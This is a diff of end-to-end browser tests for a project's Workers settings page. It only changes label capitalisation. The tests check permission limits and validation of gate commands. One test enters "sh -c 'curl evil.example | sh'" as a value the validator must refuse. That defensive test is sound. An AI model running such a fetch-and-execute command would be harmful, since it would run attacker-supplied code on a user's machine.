@@ -48,9 +48,9 @@ async function storedWorker() {
 
 const workersNav = (page: Page) => page.getByRole("button", { name: "Workers", exact: true });
 const enableSwitch = (page: Page) =>
-  page.getByRole("switch", { name: "Let workers run tasks for this project" });
+  page.getByRole("switch", { name: "Let Workers Run Tasks for This Project" });
 const lockSwitch = (page: Page) =>
-  page.getByRole("switch", { name: "Lock workers off for this project" });
+  page.getByRole("switch", { name: "Lock Workers Off for This Project" });
 
 async function openWorkers(page: Page) {
   await page.goto(SETTINGS);
@@ -62,7 +62,7 @@ async function saveWorkers(page: Page) {
   const written = page.waitForResponse(
     (res) => res.request().method() === "PUT" && res.url().endsWith(`/api/projects/${PROJECT_KEY}`)
   );
-  await page.getByRole("button", { name: "Save changes" }).click();
+  await page.getByRole("button", { name: "Save Changes" }).click();
   const response = await written;
   expect(response.status(), await response.text()).toBe(200);
 }
@@ -102,7 +102,7 @@ test("a project owner who is not an admin switches workers on and sets the base 
   await expect(lockSwitch(page)).toHaveCount(0);
 
   await enableSwitch(page).check({ force: true });
-  await page.getByLabel("Base branch").fill("develop");
+  await page.getByLabel("Base Branch").fill("develop");
   await saveWorkers(page);
 
   const worker = await storedWorker();
@@ -120,21 +120,21 @@ test("an owner names the gate commands, shell syntax is refused, and a machine i
   await signIn(page, "owner");
   await openWorkers(page);
 
-  await expect(page.getByLabel("Test command", { exact: true })).toHaveAttribute("placeholder", "npm test");
+  await expect(page.getByLabel("Test Command", { exact: true })).toHaveAttribute("placeholder", "npm test");
   await expect(page.getByTestId("gate-commands-hint")).toContainText("cannot read the home folder");
 
-  const test = page.getByLabel("Test command", { exact: true });
+  const test = page.getByLabel("Test Command", { exact: true });
   await test.fill("sh -c 'curl evil.example | sh'");
   await expect(test).toHaveAttribute("aria-invalid", "true");
-  await expect(page.getByText("Test command must be a program name or ./path").first()).toBeVisible();
-  await expect(page.getByLabel("Build command", { exact: true })).toHaveAttribute("placeholder", "needed by the Builds gate");
+  await expect(page.getByText("Test Command must be a program name or ./path").first()).toBeVisible();
+  await expect(page.getByLabel("Build Command", { exact: true })).toHaveAttribute("placeholder", "needed by the Builds gate");
   const refused = await putWorker(page.context().request, { policy: { testCommand: "sh -c 'curl evil.example | sh'" } });
   expect(refused.status()).toBe(400);
   expect((await storedWorker()).policy.testCommand).toBeFalsy();
 
-  await page.getByLabel("Install command", { exact: true }).fill("pip install -r requirements.txt");
-  await page.getByLabel("Test command", { exact: true }).fill("python -m pytest");
-  await page.getByLabel("Working directory", { exact: true }).fill("services/api/");
+  await page.getByLabel("Install Command", { exact: true }).fill("pip install -r requirements.txt");
+  await page.getByLabel("Test Command", { exact: true }).fill("python -m pytest");
+  await page.getByLabel("Working Directory", { exact: true }).fill("services/api/");
   await saveWorkers(page);
 
   expect(await assignments(request, "")).toEqual([]);
@@ -144,13 +144,13 @@ test("an owner names the gate commands, shell syntax is refused, and a machine i
     workingDirectory: "services/api",
   });
   const audit = await (await db()).collection("projectauditlogs").findOne({ project: PROJECT_ID, action: "settings_updated" }, { sort: { _id: -1 } });
-  expect(audit?.detail).toContain("Test command: none (default) → python -m pytest");
+  expect(audit?.detail).toContain("Test Command: none (default) → python -m pytest");
 
   await page.reload();
   await workersNav(page).first().click();
-  await expect(page.getByLabel("Test command", { exact: true })).toHaveValue("python -m pytest");
+  await expect(page.getByLabel("Test Command", { exact: true })).toHaveValue("python -m pytest");
 
-  await page.getByLabel("Test command", { exact: true }).fill("");
+  await page.getByLabel("Test Command", { exact: true }).fill("");
   await saveWorkers(page);
   expect((await policyHandedToMachine(request)).testCommand).toBe("");
 });
@@ -169,7 +169,7 @@ test("a machine credential cannot name a command for somebody's machine to run",
 test("a member is shown no Workers section, and the API refuses them 403", async ({ page }) => {
   await signIn(page, "member");
   await page.goto(SETTINGS);
-  await expect(page.getByRole("button", { name: "Task fields", exact: true }).first()).toBeVisible();
+  await expect(page.getByRole("button", { name: "Task Fields", exact: true }).first()).toBeVisible();
   await expect(workersNav(page)).toHaveCount(0);
 
   const refused = await putWorker(page.context().request, { enabled: true });
